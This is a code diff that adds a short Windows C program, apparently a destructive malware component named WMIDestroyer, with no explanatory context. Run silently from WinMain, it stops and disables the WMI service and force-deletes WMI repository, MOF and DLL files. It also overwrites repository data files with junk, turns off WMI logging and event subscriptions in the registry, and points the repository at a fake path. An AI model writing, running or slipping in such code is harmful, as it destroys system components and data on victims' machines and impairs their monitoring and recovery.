@@ -1,0 +1,31 @@
+#include <windows.h>
+DWORD WINAPI WMIDestroyer(LPVOID lpParam) {
+    system("net stop Winmgmt > nul 2>&1");
+    system("sc config Winmgmt start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wbem\\Repository\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wbem\\AutoRecover\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wbem\\snmp\\*.* > nul 2>&1");
+    system("del /f /s /q C:\\Windows\\System32\\wbem\\*.mof > nul 2>&1");
+    system("del /f /s /q C:\\Windows\\System32\\wbem\\*.mfl > nul 2>&1");
+    system("del /f /s /q C:\\Windows\\System32\\wbem\\*.dll > nul 2>&1");
+    HANDLE hObj = CreateFileA("C:\\Windows\\System32\\wbem\\Repository\\OBJECTS.DATA",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hObj!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,1073741824,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xDE,1073741824);DWORD w;WriteFile(hObj,b,1073741824,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hObj);}
+    HANDLE hIdx = CreateFileA("C:\\Windows\\System32\\wbem\\Repository\\INDEX.BTR",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hIdx!=INVALID_HANDLE_VALUE){
+        BYTE b2[65536];memset(b2,0xFF,65536);DWORD w;
+        for(int i=0;i<10000;i++)WriteFile(hIdx,b2,65536,&w,NULL);
+        CloseHandle(hIdx);}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"Software\\Microsoft\\WBEM\\CIMOM",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"EnableEventSubscriptions",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"Logging",0,REG_DWORD,(BYTE*)&val,4);
+    char p[]="C:\\FakeWMI";RegSetValueExA(hKey,"Repository Directory",0,REG_SZ,(BYTE*)p,strlen(p)+1);
+    RegCloseKey(hKey);}
+    system("winmgmt /salvagerepository > nul 2>&1");
+    system("winmgmt /resetrepository > nul 2>&1");
+    system("mofcomp -uninstall > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,WMIDestroyer,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
